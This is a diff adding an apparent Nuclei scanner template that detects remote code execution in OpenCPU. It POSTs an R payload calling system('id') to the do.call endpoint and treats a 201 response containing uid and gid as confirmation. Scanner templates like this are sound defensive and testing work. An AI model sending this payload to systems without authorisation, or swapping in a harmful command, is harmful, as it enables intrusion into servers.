@@ -1,0 +1,27 @@
+id: opencpu-rce
+info:
+  name: OpenCPU - Remote Code Execution
+  severity: critical
+  tags:
+  - rce
+  - opencpu
+  - oss
+  - vuln
+requests:
+- method: POST
+  path:
+  - '{{BaseURL}}/ocpu/library/base/R/do.call/json'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - uid=
+    - gid=
+  - type: status
+    status:
+    - 201
+  body: 'what=function(x){  return(system(paste(''id''), intern %3d T))}&args={}
+
+    '
